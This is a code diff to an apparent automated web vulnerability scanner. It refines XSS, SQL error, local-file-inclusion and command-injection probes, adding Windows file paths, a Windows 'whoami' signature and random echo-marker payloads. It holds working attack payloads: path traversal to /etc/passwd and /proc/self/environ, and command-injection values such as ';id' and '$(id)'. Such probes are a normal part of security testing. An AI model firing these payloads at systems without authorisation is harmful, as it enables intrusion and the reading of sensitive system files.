@@ -1126,6 +1126,8 @@ _ERROR_SIGNATURES = (
     "sqlstate", "odbc sql server driver", "microsoft ole db provider",
     "syntax error at or near", "unterminated quoted string", "pdoexception",
     "system.data.sqlclient", "division by zero",
+    # SQLite (node:sqlite, better-sqlite3, python sqlite3 all surface these)
+    "sqlite_error", "unrecognized token", "incomplete input",
 )
 
 
@@ -1276,6 +1278,12 @@ async def xss_probe(
         for payload in XSS_PAYLOADS:
             probe_url = url if is_post else _with_param(url, name, payload)
             res = await _inject_request(url, name, payload, method, form, timeout)
+            content_type = next(
+                (v for k, v in res["headers"].items() if k.lower() == "content-type"), ""
+            ).lower()
+            if content_type and "html" not in content_type:
+                # A reflected payload in text/plain, JSON or XML is not script execution.
+                continue
             body = res["body"]
             if payload in body or payload.replace('"', "&quot;") == body:
                 # Require the executable form to survive verbatim.
@@ -1307,6 +1315,8 @@ LFI_PAYLOADS: list[str] = [
     "....//....//....//....//etc/passwd",
     "/etc/passwd",
     "..\\..\\..\\..\\windows\\win.ini",
+    "C:\\windows\\win.ini",
+    "C:/windows/win.ini",
     "php://filter/convert.base64-encode/resource=index.php",
     "/proc/self/environ",
 ]
@@ -1361,6 +1371,8 @@ RCE_PAYLOADS: list[str] = [";id", "|id", "$(id)", "`id`", "&&id", ";whoami", "|w
 _RCE_SIGNATURES = (
     re.compile(r"uid=\d+\([\w\-.]+\)\s+gid=\d+"),
     re.compile(r"\b(?:www-data|apache|nginx|nobody|root)\b\s*$", re.IGNORECASE),
+    # `whoami` on Windows prints DOMAIN\\user (or NT AUTHORITY\\SYSTEM) on its own line
+    re.compile(r"(?m)^\s*(?:[A-Za-z][\w.\-]*\\[\w.$\-]+|nt authority\\[\w$ ]+)\s*$", re.IGNORECASE),
 )
 
 
@@ -1383,6 +1395,13 @@ async def rce_probe(
         params = ["cmd", "exec", "command", "ping", "host", "ip"]
 
     confirmed: list[dict[str, Any]] = []
+    # A random marker echoed back can only come from the target actually running a
+    # shell command: the application itself has no way to know that string.
+    marker = f"KALIAI{random.randint(100000, 999999)}"
+    marker_payloads = (
+        f";echo {marker}", f"|echo {marker}", f"&&echo {marker}", f"&echo {marker}",
+    )
+
     for name in params:
         for payload in RCE_PAYLOADS:
             probe_url = url if is_post else _with_param(url, name, payload)
@@ -1393,6 +1412,21 @@ async def rce_probe(
                 confirmed.append({
                     "parameter": name, "payload": payload, "url": probe_url,
                     "method": method.upper(), "signature": matched,
+                    "output_snippet": body[:300],
+                })
+                break
+        if confirmed:
+            break
+
+        for payload in marker_payloads:
+            res = await _inject_request(url, name, payload, method, form, timeout)
+            body = res["body"]
+            if marker in body and payload not in body:
+                confirmed.append({
+                    "parameter": name, "payload": payload,
+                    "url": url if is_post else _with_param(url, name, payload),
+                    "method": method.upper(),
+                    "signature": "unique echo marker executed by the target shell",
                     "output_snippet": body[:300],
                 })
                 break
